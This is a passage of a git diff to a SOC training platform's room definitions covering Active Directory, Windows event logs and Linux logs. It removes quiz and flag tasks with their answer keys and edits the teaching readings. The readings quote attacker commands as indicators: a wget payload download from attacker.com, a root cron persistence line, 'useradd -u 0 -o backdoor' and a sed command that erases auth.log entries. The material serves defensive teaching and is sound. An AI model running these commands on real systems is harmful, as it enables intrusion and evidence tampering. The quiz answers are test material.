@@ -15,6 +15,10 @@ import type {
   FlagTask,
   AnalystChoiceTask,
 } from "@/data/rooms";
+import { AD_CHANGE_CHECK } from "@/lib/missions/rooms/changeCalendarChecksG6";
+import { LINUX_FUND_PERSISTENCE } from "@/lib/missions/rooms/linuxFundamentals";
+import { WIN_EVT_ESCALATION } from "@/lib/missions/rooms/windowsEventLogs";
+import { LINUX_LOGS_GOT_IN } from "@/lib/missions/rooms/linuxLogAnalysis";
 
 // ---------------------------------------------------------------------------
 // Room 1 — Active Directory Fundamentals
@@ -28,7 +32,7 @@ const activeDirectory: Room = {
   difficulty: "intermediate",
   category: "Identity",
   estimatedMinutes: 50,
-  xp: 425,
+  xp: 445,
   icon: "🏢",
   // windows-event-logs is required, not optional: this room quotes Event IDs
   // (4768/4769/4624/4625) from its first reading onward and assumes the student
@@ -451,6 +455,9 @@ const activeDirectory: Room = {
       logTask: "ad-la2",
     } satisfies FlagTask,
 
+    // Verdict fix: the learner names the covering change record before the verdict.
+    AD_CHANGE_CHECK,
+
     // -------------------------------------------------------------------------
     // Analyst Choice — Off-hours privileged RDP logon to a Domain Controller
     // -------------------------------------------------------------------------
@@ -459,7 +466,7 @@ const activeDirectory: Room = {
       id: "ad-ac1",
       heading: "Verdict: Off-Hours Privileged RDP Logon to the Domain Controller",
       scenario:
-        "Your SIEM raises a medium-severity alert at 03:12 AM: the account 'svc-patchmgmt' established an interactive RDP session (LogonType 10) directly onto DC01, the primary Domain Controller. Any interactive logon to a Domain Controller outside business hours is configured to alert automatically, since DCs should almost never receive direct interactive sessions. The asset inventory lists JMP-PATCHMGT01 at 10.10.50.12 as the organization's patch-management jump host. Check the account, time, source workstation and source IP in the log against the IT-verification note shown with the event, then give your verdict.",
+        "Your SIEM raises a medium-severity alert at 03:12 AM: the account 'svc-patchmgmt' established an interactive RDP session (LogonType 10) directly onto DC01, the primary Domain Controller. Any interactive logon to a Domain Controller outside business hours is configured to alert automatically, since DCs should almost never receive direct interactive sessions. The asset inventory lists JMP-PATCHMGT01 at 10.10.50.12 as the organization's patch-management jump host. In the previous task you compared the account, host, source and time with the change calendar and named the record that covers this session (or found that none does). Use that, and the log, to give your verdict.",
       event: {
         id: "ad-ac1-evt-001",
         ts: "2024-11-09T03:12:00.000Z",
@@ -477,9 +484,6 @@ const activeDirectory: Room = {
           result: "Success",
           logon_type: 10,
         },
-        it_verify_result: "confirmed",
-        it_verify_message:
-          "Change ticket CHG0041932 authorizes svc-patchmgmt to RDP into DC01 during the 02:00-04:00 UTC monthly patch-validation window; approved by IT Ops on 2024-11-04.",
         raw: {
           "event.code": "4624",
           "winlog.channel": "Security",
@@ -499,9 +503,9 @@ const activeDirectory: Room = {
       } satisfies TelemetryEvent,
       correct_verdict: "benign_true_positive",
       explanation:
-        "On the surface this alert has the shape this room teaches you to worry about: LogonType 10 (RemoteInteractive, an RDP session) landing directly on a Domain Controller, at 03:12 AM, from a privileged account. Without context that is a strong lateral-movement or credential-abuse indicator. But every detail checks out against the evidence: the IT-verification note confirms change ticket CHG0041932 allows svc-patchmgmt to RDP into DC01 between 02:00 and 04:00, and 03:12 falls inside that window; the WorkstationName is JMP-PATCHMGT01 and the IpAddress is 10.10.50.12, which the asset inventory lists as the patch-management jump host. Account, target, time and source all match the approved change, so this is a benign true positive: the off-hours Domain Controller logon rule fired correctly on a real privileged RDP session, and change ticket CHG0041932 is what makes that session authorized. Close it citing the ticket; it is not a false positive, because the rule did exactly its job and calling it a misfire would invite weakening a detection you want to keep.",
+        "On the surface this alert has the shape this room teaches you to worry about: LogonType 10 (RemoteInteractive, an RDP session) landing directly on a Domain Controller, at 03:12 AM, from a privileged account. Without context that is a strong lateral-movement or credential-abuse indicator. But every detail checks out against the evidence: change record CHG0041932 in the calendar allows svc-patchmgmt to RDP into DC01 from JMP-PATCHMGT01 between 02:00 and 04:00 UTC, and 03:12 falls inside that window (CHG0041927, the look-alike, is for DC02); the WorkstationName is JMP-PATCHMGT01 and the IpAddress is 10.10.50.12, which the asset inventory lists as the patch-management jump host. Account, target, time and source all match the approved change, so this is a benign true positive: the off-hours Domain Controller logon rule fired correctly on a real privileged RDP session, and change ticket CHG0041932 is what makes that session authorized. Close it citing the ticket; it is not a false positive, because the rule did exactly its job and calling it a misfire would invite weakening a detection you want to keep.",
       fp_trap:
-        "It is tempting to escalate immediately purely on pattern-matching: privileged account + Domain Controller + interactive logon type + off-hours timestamp is exactly the shape of the AD attack patterns this room teaches. But context always outranks pattern alone. If either corroborating fact had been missing (an unrecognized source workstation, or no matching change ticket) the correct verdict would flip immediately to escalate, because a privileged interactive session on a DC with no explanation is one of the highest-risk things a SOC analyst can see. Always check the WorkstationName against known admin infrastructure and the account's IT verification status before closing an alert like this.",
+        "It is tempting to escalate immediately purely on pattern-matching: privileged account + Domain Controller + interactive logon type + off-hours timestamp is exactly the shape of the AD attack patterns this room teaches. But context always outranks pattern alone. If either corroborating fact had been missing (an unrecognized source workstation, or no matching change ticket) the correct verdict would flip immediately to escalate, because a privileged interactive session on a DC with no explanation is one of the highest-risk things a SOC analyst can see. Always check the WorkstationName against known admin infrastructure and the change calendar before closing an alert like this.",
       xp: 30,
     } satisfies AnalystChoiceTask,
   ],
@@ -519,7 +523,7 @@ const windowsEventLogs: Room = {
   difficulty: "intermediate",
   category: "Log Analysis",
   estimatedMinutes: 50,
-  xp: 195,
+  xp: 185,
   icon: "📋",
   prerequisites: ["windows-fundamentals", "log-entry-anatomy"],
   tasks: [
@@ -584,45 +588,7 @@ const windowsEventLogs: Room = {
       },
     } satisfies ReadingTask,
 
-    // -------------------------------------------------------------------------
-    // Question 1
-    // -------------------------------------------------------------------------
-    {
-      type: "question",
-      id: "win-evtlogs-q1",
-      question:
-        "You see Event ID 4624 on SERVER01. The LogonType field is 3, and the IpAddress is the IP of a user workstation (WKST22). Why is this potentially suspicious and what attack technique does it suggest?",
-      options: [
-        "LogonType 3 is an interactive console logon, so an administrator was typing at SERVER01's keyboard",
-        "LogonType 3 is a network logon from WKST22 to SERVER01. Possible lateral movement if the account does not normally do this",
-        "LogonType 3 is a batch logon, so a scheduled task running on WKST22 authenticated to SERVER01",
-        "LogonType 3 is RemoteInteractive, so a user on WKST22 opened an RDP session to SERVER01",
-      ],
-      answer: 1,
-      explanation:
-        "LogonType 3 = network logon. This means a process on WKST22 authenticated to SERVER01 across the network (like accessing a file share or using PsExec/WMI to run commands). On its own, a workstation-to-server Type 3 logon is routine (file shares, printers, SYSVOL/GPO pulls generate it all day), so the logon type alone proves nothing. It becomes a lateral movement indicator only against the baseline: an account that does not normally touch SERVER01, a privileged/admin account, or a logon followed by remote execution (e.g., 7045 service install, 4688 from PsExec/WMI). That is why the answer is 'possible' lateral movement, pending that baseline check. LogonType 2 is the console/interactive value, and LogonType 10 is RDP: neither is 3, and batch logons (scheduled tasks) are LogonType 4.",
-      xp: 25,
-    } satisfies QuestionTask,
 
-    // -------------------------------------------------------------------------
-    // Question 4 — LogonType
-    // -------------------------------------------------------------------------
-    {
-      type: "question",
-      id: "win-evtlogs-q4",
-      question:
-        "Which LogonType in Event ID 4624 indicates that a user connected via Remote Desktop Protocol (RDP)?",
-      options: [
-        "LogonType 2",
-        "LogonType 3",
-        "LogonType 10",
-        "LogonType 5",
-      ],
-      answer: 2,
-      explanation:
-        "LogonType 10 = RemoteInteractive, which is the value for RDP sessions. LogonType 2 is a console logon (physically at the keyboard). LogonType 3 is a network logon (accessing shared resources like file shares). LogonType 5 is a service account logon when a Windows service starts. Knowing these values is essential for understanding how a user or attacker accessed a system.",
-      xp: 20,
-    } satisfies QuestionTask,
     // -------------------------------------------------------------------------
     // Question 3 — 4688 command line
     // -------------------------------------------------------------------------
@@ -650,7 +616,7 @@ const windowsEventLogs: Room = {
       type: "reading",
       id: "win-evtlogs-r3",
       heading: "Attack Patterns in Event Logs and How to Build Detections",
-      content: `Knowing individual Event IDs is only step one. Real SOC work is about recognizing **patterns**: combinations and sequences of events that together tell a story of an attack.\n\n**Pattern 1: Password Spray Attack**\nA password spray is when an attacker tries one common password (like "Company2024!" or "Summer2024") against many different user accounts. It is the opposite of brute force (many passwords against one account). Spraying works because each account sees only one or two wrong guesses, which stays under the lockout threshold, while across hundreds of accounts a weak password is likely to match somewhere.\n\nWhat you see in logs:\n- Dozens or hundreds of **Event ID 4625** (failed logon) within a short time window\n- **LogonType 3** (network): the attacker is not physically present\n- **SubStatus 0xC000006A** (wrong password): consistent, meaning the accounts DO exist\n- **Multiple different TargetUserNames** from the **same IpAddress**\n- Possibly 1–2 **Event ID 4624** (successful logon) at the end, indicating the spray found a valid credential\n\nResponse: Block the source IP, check if any account had a successful logon (4624) immediately following the failures, reset any accounts that were successfully compromised, alert the user.\n\n**Pattern 2: Lateral Movement**\nOnce inside the network, attackers move horizontally, from the initial foothold machine to other more valuable systems (servers, domain controllers).\n\nWhat you see in logs:\n- **Event ID 4624 LogonType 3** on a server. A workstation opening a Type 3 logon to a *server* is itself routine. SMB file shares, printers, pulling GPOs from SYSVOL, and DFS generate exactly this all day long, so it is **not** suspicious on its own. What stands out against a normal baseline is **workstation-to-workstation** Type 3 logons, or a **privileged/admin account** authenticating to a server it never normally touches\n- The account used may be a **local administrator account** with the same password across multiple machines (common misconfiguration). Pass-the-hash with a shared local admin credential is a classic lateral-movement path\n- Shortly after, **Event ID 4688** on the server showing reconnaissance commands (whoami, ipconfig, net group)\n- Possibly **Event ID 4648** on the source workstation showing explicit credential use\n\n**Pattern 3: Privilege Escalation**\nAn attacker who gained access as a low-privilege user attempts to gain admin rights.\n\nWhat you see in logs:\n- **Event ID 4728 or 4732**: user added to an admin group\n- **Event ID 4672** appearing for that account on the next logon\n- The account performing the change may itself be a recently compromised account\n\n**Pattern 4: Persistence via Scheduled Task**\nAn attacker creates a scheduled task to maintain access even if their initial foothold is discovered and removed.\n\nWhat you see in logs:\n- **Event ID 4698**: new scheduled task created\n- The task runs from an unusual location (\`C:\\Users\\Public\\\`, \`C:\\Temp\\\`, \`C:\\ProgramData\\\`)\n- The task runs under **SYSTEM** or an admin account\n- **Event ID 4688** showing the task executing at the scheduled time\n\n**Pattern 5: Log Clearing (Last Resort Attacker Action)**\n- **Event ID 1102**: Security log cleared\n- This often means the attacker is done and cleaning up, OR they became alarmed and are trying to erase evidence\n- Even if the log is cleared, events may still exist in SIEM if forwarding was in place\n- Always check SIEM for activity in the minutes/hours before the log clear event\n\n**Correlating Events Across Machines**\n\nA single event on a single machine rarely tells the full story. The power of a SIEM is correlating events across thousands of machines:\n- 4625 failures on DC01 + 4624 success on FILESERVER01 from same IP = lateral movement\n- 4688 (whoami) on WORKSTATION15 + 4648 on WORKSTATION15 + 4624 LogonType3 on DC01 from WORKSTATION15 = lateral movement to DC\n\n**Investigation Workflow**\nWhen an alert fires:\n1. Identify the **who** (user account), **what** (Event ID), **when** (timestamp), **where** (source and destination machines), and **from where** (source IP)\n2. Look back in time: what happened before this event on the same machine?\n3. Look at other machines: is the same account active on multiple systems simultaneously?\n4. Look forward: what happened after this event?\n5. Check if the account has a legitimate reason for this activity (are they in IT? is this during business hours? does a change ticket exist?)\n6. Escalate or close based on findings`,
+      content: `Knowing individual Event IDs is only step one. Real SOC work is about recognizing **patterns**: combinations and sequences of events that together tell a story of an attack.\n\n**Pattern 1: Password Spray Attack**\nA password spray is when an attacker tries one common password (like "Company2024!" or "Summer2024") against many different user accounts. It is the opposite of brute force (many passwords against one account). Spraying works because each account sees only one or two wrong guesses, which stays under the lockout threshold, while across hundreds of accounts a weak password is likely to match somewhere.\n\nWhat you see in logs:\n- Dozens or hundreds of **Event ID 4625** (failed logon) within a short time window\n- **LogonType 3** (network): the attacker is not physically present\n- **SubStatus 0xC000006A** (wrong password): consistent, meaning the accounts DO exist\n- **Multiple different TargetUserNames** from the **same IpAddress**\n- Possibly 1–2 **Event ID 4624** (successful logon) at the end, indicating the spray found a valid credential\n\nResponse: Block the source IP, check if any account had a successful logon (4624) immediately following the failures, reset any accounts that were successfully compromised, alert the user.\n\n**Pattern 2: Lateral Movement**\nOnce inside the network, attackers move horizontally, from the initial foothold machine to other more valuable systems (servers, domain controllers).\n\nWhat you see in logs:\n- **Event ID 4624 LogonType 3** on a server. A workstation opening a Type 3 logon to a *server* is itself routine. SMB file shares, printers, pulling GPOs from SYSVOL, and DFS generate exactly this all day long, so it is **not** suspicious on its own. What stands out against a normal baseline is **workstation-to-workstation** Type 3 logons, or a **privileged/admin account** authenticating to a server it never normally touches\n- The account used may be a **local administrator account** with the same password across multiple machines (common misconfiguration). Pass-the-hash with a shared local admin credential is a classic lateral-movement path\n- Shortly after, **Event ID 4688** on the server showing reconnaissance commands (whoami, ipconfig, net group)\n- Possibly **Event ID 4648** on the source workstation showing explicit credential use\n\n**Pattern 3: Privilege Escalation**\nAn attacker who gained access as a low-privilege user attempts to gain admin rights.\n\nWhat you see in logs:\n- **Event ID 4728 or 4732**: user added to an admin group\n- **Event ID 4672** appearing for that account on the next logon\n- The account performing the change may itself be a recently compromised account\n\n**Pattern 4: Persistence via Scheduled Task**\nAn attacker creates a scheduled task to maintain access even if their initial foothold is discovered and removed.\n\nWhat you see in logs:\n- **Event ID 4698**: new scheduled task created\n- The task runs from an unusual location (\`C:\\Users\\Public\\\`, \`C:\\Temp\\\`, \`C:\\ProgramData\\\`)\n- The task runs under **SYSTEM** or an admin account\n- **Event ID 4688** showing the task executing at the scheduled time\n\n**Pattern 5: Log Clearing (Last Resort Attacker Action)**\n- **Event ID 1102**: Security log cleared\n- This often means the attacker is done and cleaning up, OR they became alarmed and are trying to erase evidence\n- Even if the log is cleared, events may still exist in SIEM if forwarding was in place\n- Always check SIEM for activity in the minutes/hours before the log clear event\n- The 1102 itself names who cleared the log (SubjectUserName) and the session that did it (SubjectLogonId). Match that logon ID to the TargetLogonId of a 4624 and the SubjectLogonId of a 4672 to tie the clear to one specific privileged logon\n\n**Correlating Events Across Machines**\n\nA single event on a single machine rarely tells the full story. The power of a SIEM is correlating events across thousands of machines:\n- 4625 failures on DC01 + 4624 success on FILESERVER01 from same IP = lateral movement\n- 4688 (whoami) on WORKSTATION15 + 4648 on WORKSTATION15 + 4624 LogonType3 on DC01 from WORKSTATION15 = lateral movement to DC\n\n**Investigation Workflow**\nWhen an alert fires:\n1. Identify the **who** (user account), **what** (Event ID), **when** (timestamp), **where** (source and destination machines), and **from where** (source IP)\n2. Look back in time: what happened before this event on the same machine?\n3. Look at other machines: is the same account active on multiple systems simultaneously?\n4. Look forward: what happened after this event?\n5. Check if the account has a legitimate reason for this activity (are they in IT? is this during business hours? does a change ticket exist?)\n6. Escalate or close based on findings\n\n**Writing the escalation note.** The person you escalate to may read it on a phone. Give three things: what happened as a short chain in time order (source, account, change, with UTC times), the impact with its reason (for example P1 because an outside attacker now holds domain admin rights), and the actions you need approved now, each naming the exact account, group or address. On 4728 and 4732, remember that TargetUserName is the group and MemberName is the account that was added.`,
     } satisfies ReadingTask,
 
     // -------------------------------------------------------------------------
@@ -732,23 +698,9 @@ const windowsEventLogs: Room = {
       ],
     } satisfies LogAnalysisTask,
 
-    // -------------------------------------------------------------------------
-    // Flag Task: what the attacker does with a sprayed account. SubStatus codes are already
-    // asked in the Reading 2 checkpoint and Log Analysis 1, and a SubStatus flag repeated
-    // them (learner reports 2026-10-17 and 2026-10-19). Reading 2 teaches the account-
-    // management IDs that no other task tests, so the flag applies one of those: a
-    // global group (Domain Admins) is 4728, a machine-local group is 4732.
-    // -------------------------------------------------------------------------
-    {
-      type: "flag",
-      id: "win-evtlogs-flag1",
-      logTask: "win-evtlogs-la1",
-      prompt:
-        "The password spray above lands: a few minutes later 203.0.113.45 logs on successfully as svc_backup (Event ID 4624). svc_backup was wrongly delegated the right to manage the Domain Admins group, and the attacker uses that right to add svc_backup to it. Which Event ID will the domain controller's Security log record for this group change? Enter the number only.",
-      answer: "4728",
-      hint: "Domain Admins is a domain-wide global group, not a group local to one machine. Reading 2 lists separate Event IDs for a member added to a global group and to a local group.",
-      xp: 30,
-    } satisfies FlagTask,
+    // Rule 1 production task: chain raw Security events and write the escalation note (replaces q1, q4 and flag1).
+    WIN_EVT_ESCALATION,
+
 
   ],
 };
@@ -765,7 +717,7 @@ const linuxFundamentals: Room = {
   difficulty: "beginner",
   category: "Endpoint Security",
   estimatedMinutes: 45,
-  xp: 150,
+  xp: 125,
   icon: "🐧",
   prerequisites: ["networking-fundamentals"],
   tasks: [
@@ -804,25 +756,6 @@ const linuxFundamentals: Room = {
       },
     } satisfies ReadingTask,
 
-    // -------------------------------------------------------------------------
-    // Question 1
-    // -------------------------------------------------------------------------
-    {
-      type: "question",
-      id: "linux-fund-q1",
-      question:
-        "During a Linux investigation, you run 'find / -perm -4000 -type f 2>/dev/null' and find '/tmp/update_helper' in the results. Why is this significant?",
-      options: [
-        "Expected: package installers often stage SUID helper binaries in /tmp while they run",
-        "Any user who runs it gets its owner's rights (likely root), so it may be a planted backdoor",
-        "Low risk: the SUID bit affects the file's owner when they run it, not other users",
-        "Leftover from a failed install: delete it at once so nobody can use it to get root",
-      ],
-      answer: 1,
-      explanation:
-        "The SUID (Set User ID) bit makes a program run as the file's owner, not as the user who starts it. Legitimate SUID binaries (like /usr/bin/passwd and /usr/bin/sudo) live in standard system directories, so a SUID file in world-writable /tmp with an innocent-looking name is a major red flag for a root backdoor. 'Installers stage SUID helpers in /tmp' is not normal practice. Packages install SUID binaries to system paths. 'Affects the owner, not other users' has SUID backwards: it matters precisely when someone OTHER than the owner runs it. 'Delete it at once' is the right worry at the wrong time. First preserve and examine it ('ls -la /tmp/update_helper', 'file /tmp/update_helper', a hash and a copy), because the file is evidence of how the attacker escalated.",
-      xp: 30,
-    } satisfies QuestionTask,
 
     // -------------------------------------------------------------------------
     // Question 2
@@ -853,26 +786,9 @@ const linuxFundamentals: Room = {
       heading: "Processes, Cron Jobs, SSH: Attacker Persistence on Linux",
       content: `Attackers do not want to be a one-time visitor. They want to come back whenever they choose. On Linux, the three most common persistence mechanisms are: processes (malware running continuously), cron jobs (scheduled malicious tasks), and SSH backdoors (added public keys). Knowing these lets you find persistence during an investigation.\n\n**Processes**\n\nEvery running program is a **process** with a unique **PID (Process ID)**. Processes have a parent-child relationship, when a process spawns another, the new process is its child. This forms a **process tree**.\n\nThe mother of all processes is **init** (PID 1, now typically systemd on modern Linux). Everything else descends from it. An attacker's malware process should logically descend from something: what is its parent? If \`kworker\` (which looks like a legitimate kernel worker) has a parent of \`bash\`, something renamed itself to hide.\n\nKey commands:\n- \`ps aux\`: shows all running processes. Columns: USER, PID, %CPU, %MEM, START, TIME, COMMAND.\n- \`ps auxf\`: shows the process tree (forest view)\n- \`pstree -p\`: visual process tree with PIDs\n- \`ls -la /proc/PID/exe\`: the real executable path for process PID (reveals malware that deleted its binary after starting)\n- \`cat /proc/PID/cmdline\`: full command line (null-separated, use \`tr '\\0' ' '\` to read)\n- \`lsof -p PID\`: all files and network connections open by PID\n- \`kill -9 PID\`: forcefully terminate a process (signal 9 = SIGKILL)\n\nSuspicious process indicators:\n- Process with a name resembling a system process (\`kworkerr\`, \`systemdd\`) but running from /tmp or /home\n- Process with no associated binary on disk (\`ls -la /proc/PID/exe\` → '(deleted)')\n- Process listening on an unusual port\n- Process using high CPU at odd hours\n\n**Cron: Scheduled Tasks**\n\n**cron** is the Linux task scheduler. It runs commands at specified times and intervals. Think of it like Windows Task Scheduler. Cron is a beloved attacker persistence tool because cron jobs survive reboots.\n\nCron configuration locations (all must be checked during an investigation):\n- \`/etc/crontab\`: system-wide cron table\n- \`/etc/cron.d/\`: directory of cron files (individual files per application/service)\n- \`/etc/cron.daily/\`, \`/etc/cron.hourly/\`, \`/etc/cron.weekly/\`, \`/etc/cron.monthly/\`: scripts run on those intervals\n- \`crontab -l\`: list the current user's personal cron jobs\n- \`crontab -l -u alice\`: list alice's cron jobs (as root)\n- \`/var/spool/cron/crontabs/\`: where user crontabs are stored on disk\n\nCron time format: \`* * * * * command\` = minute, hour, day of month, month, day of week. In the system-wide files (\`/etc/crontab\` and \`/etc/cron.d/*\`) there is a sixth field (the **user** the command runs as) between the schedule and the command: \`* * * * * root command\`. Personal crontabs (\`crontab -e\`) have no user field.\n- \`*/5 * * * * /tmp/.update\`: run /tmp/.update every 5 minutes. This is malicious.\n- \`0 3 * * * /bin/bash /home/alice/.bashrc.d/sync.sh\`: runs a script at 3 AM daily. Worth checking what that script does.\n\nAttacker cron persistence: \`echo '* * * * * root /tmp/.update 2>/dev/null' >> /etc/cron.d/sysupdate\` (note the user field, required in /etc/cron.d)\n\n**SSH: Secure Shell**\n\nSSH is how administrators remotely log into Linux servers. It is also an attacker's preferred remote access method because SSH connections are encrypted and blend in with legitimate admin traffic.\n\nKey SSH files:\n- \`/etc/ssh/sshd_config\`: SSH server configuration:\n - \`PermitRootLogin no/yes\`: should be 'no' on production servers (attackers try to log in as root directly)\n - \`PasswordAuthentication yes/no\`: password-based SSH should be disabled if key-based auth is available\n - \`AllowUsers alice bob\`: whitelist of allowed users\n- \`~/.ssh/authorized_keys\`: public SSH keys that are allowed to log in as this user WITHOUT a password\n- \`~/.ssh/known_hosts\`: SSH servers this user has previously connected to\n- \`~/.bash_history\`: history of commands the user ran\n\n**SSH Backdoor: Most Common Attacker Persistence**\nAn attacker who gains temporary access to a Linux system often adds their own SSH public key to \`/root/.ssh/authorized_keys\` or \`/home/alice/.ssh/authorized_keys\`. This gives them permanent, password-free SSH access even after the original vulnerability is patched.\n\nInvestigation checklist:\n- \`cat /root/.ssh/authorized_keys\`: are there keys that do not belong?\n- \`cat /home/*/.ssh/authorized_keys\`: check all users\n- \`find /home -name authorized_keys -newer /etc/passwd\`: recently modified authorized_keys files\n- Compare with your known-good baseline if available\n\n**Package Management, What Gets Installed**\n\n- Debian/Ubuntu: \`apt\`: installs packages to standard paths (\`/usr/bin/\`, \`/usr/share/\`, etc.)\n- RHEL/CentOS/Fedora: \`yum\` or \`dnf\`\n- Check installed packages: \`dpkg -l\` (Debian) or \`rpm -qa\` (RHEL)\n- Attackers sometimes install tools via the package manager: \`apt install nmap netcat socat masscan\`: these would appear in the package list and in package manager logs.`,
     } satisfies ReadingTask,
+    // Signature exercise: find persistence in raw listings (replaces q1, q3 and flag1).
+    LINUX_FUND_PERSISTENCE,
 
-    // -------------------------------------------------------------------------
-    // Question 3
-    // -------------------------------------------------------------------------
-    {
-      type: "question",
-      id: "linux-fund-q3",
-      question:
-        "An analyst finds this line in /etc/cron.d/sysupdate on a compromised web server: '*/5 * * * * root /tmp/.cache 2>/dev/null'. What does this do and why is it malicious?",
-      options: [
-        "A routine job that refreshes a package-metadata cache as root every five minutes",
-        "Every 5 minutes root runs a hidden file from /tmp with errors silenced: persistence",
-        "It runs as whoever created the file: the 'root' field is a comment, not the run-as user",
-        "'*/5' applies to the hour field, so the job fires once every five hours",
-      ],
-      answer: 1,
-      explanation:
-        "Cron's schedule fields are minute, hour, day of month, month, day of week, so '*/5 * * * *' means every 5 minutes. In /etc/cron.d files the sixth field is the run-as user: here 'root'. '/tmp/.cache' is a hidden file (dot prefix) in world-writable /tmp, and '2>/dev/null' silences errors: textbook attacker persistence that survives reboots. 'A routine package-metadata job' does not fit: package tools run from system paths, not a hidden file in /tmp. 'Runs as whoever created the file' ignores the user field that system cron files require. '*/5 applies to the hour field' misreads the position: the first field is minutes. Response: preserve copies of the file and the cron entry, stop the process, remove /etc/cron.d/sysupdate and /tmp/.cache, then find out how the attacker got in.",
-      xp: 30,
-    } satisfies QuestionTask,
     // -------------------------------------------------------------------------
     // Log Analysis — Suspicious sudo (linux_execve / sudo_command)
     // -------------------------------------------------------------------------
@@ -938,18 +854,6 @@ const linuxFundamentals: Room = {
       ],
     } satisfies LogAnalysisTask,
 
-    // -------------------------------------------------------------------------
-    // Flag Task
-    // -------------------------------------------------------------------------
-    {
-      type: "flag",
-      id: "linux-fund-flag1",
-      prompt:
-        "The alert context names the service account, but detection rules usually match on numeric IDs. In the auditd event above, find the real (not effective) user ID of the account that launched sudo, and enter that number.",
-      answer: "33",
-      hint: "auditd keeps two identities on every record: who launched the program, and who the program runs as. You want the first one.",
-      xp: 25,
-    } satisfies FlagTask,
 
   ],
 };
@@ -966,7 +870,7 @@ const linuxLogAnalysis: Room = {
   difficulty: "intermediate",
   category: "Log Analysis",
   estimatedMinutes: 45,
-  xp: 200,
+  xp: 140,
   icon: "🔍",
   prerequisites: ["linux-fundamentals", "log-entry-anatomy"],
   tasks: [
@@ -988,25 +892,6 @@ const linuxLogAnalysis: Room = {
       },
     } satisfies ReadingTask,
 
-    // -------------------------------------------------------------------------
-    // Question 1
-    // -------------------------------------------------------------------------
-    {
-      type: "question",
-      id: "linux-logs-q1",
-      question:
-        "What is the key difference between /var/log/auth.log (Debian/Ubuntu) and /var/log/audit/audit.log (auditd), and why does a SOC team need both?",
-      options: [
-        "Both hold the same data in text and binary form, so checking either one is enough",
-        "auth.log holds userspace auth events (sshd, sudo, PAM); audit.log holds kernel-sourced syscall records of what actually executed",
-        "auth.log holds only remote logins, while audit.log holds only local console logins",
-        "audit.log exists only on RHEL-family systems and auth.log only on Debian-family ones",
-      ],
-      answer: 1,
-      explanation:
-        "auth.log is produced by userspace processes (sshd, sudo, PAM) and is a regular file that can be modified or cleared. auditd hooks into the Linux kernel's audit subsystem. It records syscalls (such as every execve) at the kernel level, independent of whether the application chooses to log anything, and each record carries a kernel-generated serial number, so gaps from deleted entries are detectable. It is not tamper-proof: audit.log is still an ordinary root-writable file, and root can stop auditd or flush its rules unless the rules are locked with 'auditctl -e 2', which is why forwarding to a SIEM matters. Together they are complementary: auth.log gives human-readable event context, auditd gives kernel-verified command execution records. For forensics, auditd's 'auid' (audit user ID) field tracks the original login even after sudo/su changes.",
-      xp: 30,
-    } satisfies QuestionTask,
 
     // -------------------------------------------------------------------------
     // Question 2 — journalctl
@@ -1118,18 +1003,6 @@ const linuxLogAnalysis: Room = {
       ],
     } satisfies LogAnalysisTask,
 
-    // -------------------------------------------------------------------------
-    // Flag Task
-    // -------------------------------------------------------------------------
-    {
-      type: "flag",
-      id: "linux-logs-flag1",
-      prompt:
-        "Look at the SSH brute force log event above. Which IP address should the firewall block to stop these attempts?",
-      answer: "198.51.100.45",
-      hint: "An sshd log line names the address each attempt came from. That is not the same as the address of the server under attack.",
-      xp: 20,
-    } satisfies FlagTask,
 
     // -------------------------------------------------------------------------
     // Reading 3 — Common Attack Indicators in Linux Logs
@@ -1138,48 +1011,13 @@ const linuxLogAnalysis: Room = {
       type: "reading",
       id: "linux-logs-r3",
       heading: "Common Attack Indicators in Linux Logs",
-      content: `As a SOC analyst, you will develop an eye for anomalies: log entries that stand out because they are unusual, suspicious, or simply wrong. Here is a compilation of the most important attack indicators to look for across Linux log files.\n\n**Authentication Indicators**\n\n- **Multiple 'Failed password for root'** from the same external IP: Automated brute force against the root account. Common and usually noise, but track if intensity increases or switches to valid usernames.\n- **'Accepted password for root'** from any external IP: Very suspicious. Root SSH login should be disabled (\`PermitRootLogin no\`). If you see a successful root login from an external IP, treat it as a critical incident immediately.\n- **'Failed password for invalid user X'**: The username X does not exist. Attacker is guessing usernames. Compile a list of attempted usernames. They may reveal attacker knowledge about your organization's naming convention.\n- **Sudden stop in SSH failures followed by successful login**: Brute force succeeded. Investigate the session.\n- **SSH login from a new country for a known user**: Possible credential theft. Cross-reference with business travel records.\n\n**Privilege Escalation Indicators**\n\n- **sudo: user NOT in sudoers file**: \`sudo: alice : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/bin/bash\` (the user's terminal shows 'alice is not in the sudoers file'). A user tried to run sudo but is not authorized. Could be an attacker trying privilege escalation with a compromised low-priv account.\n- **sudo command = 'bash', 'sh', 'su'**: \`sudo bash\` or \`sudo su -\` spawns an unrestricted root shell. Legitimate admins occasionally do this, but it should be rare and expected.\n- **Modification of /etc/sudoers or /etc/sudoers.d/**: auditd key 'sudoers_change'. Any modification is extremely sensitive.\n- **New user added with UID 0**: \`useradd -u 0 -o backdoor\` creates a second root account. Look for new entries in /etc/passwd with UID 0.\n\n**Persistence Indicators**\n\n- **New cron entries appearing in /var/spool/cron/ or /etc/cron.d/**: auditd key 'cron_change'. Legitimate cron additions are usually documented changes. Unexpected ones are red flags.\n- **wget or curl commands downloading to /tmp**: \`wget http://attacker.com/payload -O /tmp/.x\`: downloading a payload. Check web server logs if the download source is internal.\n- **chmod +x or chmod 4755 on files in /tmp**: Making downloaded files executable, or adding SUID.\n- **New entries in ~/.ssh/authorized_keys**: SSH backdoor. auditd 'ssh_key_change' key.\n- **New service enabled**: \`systemctl enable malicious.service\`\n\n**Lateral Movement and Exfiltration Indicators**\n\n- **SSH outbound from a server** (not a workstation): Servers should not be initiating SSH connections to external IPs. This is a common sign of a compromised server being used as a pivot point.\n- **curl/wget to external IPs from a server** that normally only serves web traffic: Possible data exfiltration or C2 beacon.\n- **Large data transfers detected in web server access.log**: POST requests with large body sizes to unusual endpoints could be exfiltration via the web application.\n- **New listening ports**: \`netstat -tulpn\` or \`ss -tulpn\` shows a new port listening that was not there before: possible backdoor shell.\n\n**Log Tampering Indicators**\n\n- **Timestamps jump or gap**: If auth.log shows 10:00 then jumps to 14:00 with no entries, someone may have deleted log lines with \`sed -i '/root/d' /var/log/auth.log\`.\n- **Log file modification time is newer than last entries**: The file was written after the last log entry: possible log editing.\n- **auditd reports file open for write on /var/log/auth.log**: An attacker editing the log file.\n- **journald logs show gaps**: Systemd journal has sequence numbers. Gaps indicate tampering.\n\n**Investigation Workflow for Linux Incidents**\n\n1. **Confirm the scope**: Which machine? What time did suspicious activity start? Is this one machine or many?\n2. **Check authentication first**: auth.log, who logged in, when, from 